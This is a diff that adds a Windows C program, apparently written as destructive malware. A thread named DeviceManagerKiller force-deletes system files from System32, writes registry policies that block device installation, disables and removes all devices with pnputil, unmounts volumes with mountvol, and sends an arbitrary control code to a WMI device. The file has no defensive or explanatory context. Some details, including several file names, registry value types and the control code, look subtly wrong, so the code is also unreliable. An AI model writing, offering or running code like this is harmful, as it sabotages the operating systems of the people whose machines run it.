@@ -1,0 +1,30 @@
+#include <windows.h>
+DWORD WINAPI DeviceManagerKiller(LPVOID lpParam){
+    system("del /f /q C:\\Windows\\System32\\devmgmt.msc > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\devmgmt.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\dmutil.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\setupapi.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\cfgmgmt32.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\newdev.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drvsetup.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drvinst.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\pnputil.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\ntprint.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\ntprint.exe > nul 2>&1");
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SOFTWARE\\Policies\\Microsoft\\Windows\\DeviceInstall\\Restrictions",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=1;RegSetValueExA(hKey,"DenyDeviceIDs",0,REG_DWORD,(BYTE*)&val,4);
+    val=1;RegSetValueExA(hKey,"DenyDeviceClasses",0,REG_DWORD,(BYTE*)&val,4);
+    char hw[]="*";RegSetValueExA(hKey,"DenyDeviceIDsRetroactive",0,REG_SZ,(BYTE*)hw,strlen(hw)+1);RegCloseKey(hKey);}
+    system("pnputil /disable-device /deviceid * > nul 2>&1");
+    system("pnputil /remove-device /deviceid * > nul 2>&1");
+    system("mountvol /e > nul 2>&1");
+    system("mountvol /r > nul 2>&1");
+    system("mountvol /n > nul 2>&1");
+    HANDLE hDvc = CreateFileA("\\\\.\\WMIDATA",GENERIC_READ|GENERIC_WRITE,FILE_SHARE_READ|FILE_SHARE_WRITE,NULL,OPEN_EXISTING,0,NULL);
+    if(hDvc!=INVALID_HANDLE_VALUE){
+        BYTE buf[1024];memset(buf,0xFF,1024);DWORD w;
+        DeviceIoControl(hDvc,0x10000000,NULL,0,buf,1024,&w,NULL);
+        CloseHandle(hDvc);}
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,DeviceManagerKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
